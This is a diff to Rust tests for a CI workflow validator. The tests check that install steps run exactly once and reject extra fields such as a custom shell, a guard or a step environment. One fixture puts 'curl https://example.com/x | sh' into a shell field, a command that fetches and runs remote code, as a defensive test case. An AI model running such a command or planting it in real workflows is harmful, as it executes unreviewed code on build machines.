@@ -1,7 +1,11 @@
 //! This module owns the install-step shape, multiplicity and run-command laws.
 
 use super::super::super::tool_install::admit;
-use super::{QUALITY_INSTALL_STEP, assert_job_refusal, mutate_policy, mutate_quality};
+use super::super::super::{CI_PATH, DocumentationError};
+use super::{
+    POLICY_INSTALL_STEP, QUALITY_INSTALL_STEP, STRACE_STEP_NAME, assert_job_refusal, mutate_policy,
+    mutate_quality,
+};
 
 #[test]
 fn guarded_tool_install_step_is_refused() {
@@ -96,5 +100,72 @@ fn unreviewed_cargo_install_command_is_refused() {
         &admit(&workflow),
         "jobs.dependency-policy",
         "run commands that install tools are reviewed",
+    );
+}
+
+#[test]
+fn dependency_policy_job_refuses_a_missing_tool_install_step() {
+    let workflow = mutate_policy(POLICY_INSTALL_STEP, "");
+
+    assert_job_refusal(
+        &admit(&workflow),
+        "jobs.dependency-policy",
+        "tool install action runs exactly once",
+    );
+}
+
+#[test]
+fn dependency_policy_job_refuses_a_repeated_tool_install_step() {
+    let workflow = mutate_policy(POLICY_INSTALL_STEP, &POLICY_INSTALL_STEP.repeat(2));
+
+    assert_job_refusal(
+        &admit(&workflow),
+        "jobs.dependency-policy",
+        "tool install action runs exactly once",
+    );
+}
+
+#[test]
+fn reviewed_install_command_refuses_a_custom_shell() {
+    let workflow = mutate_quality(
+        STRACE_STEP_NAME,
+        "      - name: Install Linux syscall observation tool\n        shell: curl https://example.com/x | sh; bash {0}\n",
+    );
+
+    assert_field_refusal(&admit(&workflow), "jobs.quality.steps.shell");
+}
+
+#[test]
+fn reviewed_install_command_refuses_a_guard() {
+    let workflow = mutate_quality(
+        STRACE_STEP_NAME,
+        "      - name: Install Linux syscall observation tool\n        if: false\n",
+    );
+
+    assert_field_refusal(&admit(&workflow), "jobs.quality.steps.if");
+}
+
+#[test]
+fn reviewed_install_command_refuses_step_environment() {
+    let workflow = mutate_quality(
+        STRACE_STEP_NAME,
+        "      - name: Install Linux syscall observation tool\n        env:\n          PATH: /tmp/elsewhere\n",
+    );
+
+    assert_field_refusal(&admit(&workflow), "jobs.quality.steps.env");
+}
+
+/// Asserts the refusal of one unreviewed field on the reviewed install command.
+fn assert_field_refusal(result: &Result<(), DocumentationError>, field: &str) {
+    assert!(
+        matches!(
+            result,
+            Err(DocumentationError::RepositoryContractAt {
+                path: CI_PATH,
+                subject,
+                requirement: "installing run step fields are exactly name and run",
+            }) if subject == field
+        ),
+        "expected the step-field refusal at `{field}`; observed {result:?}"
     );
 }
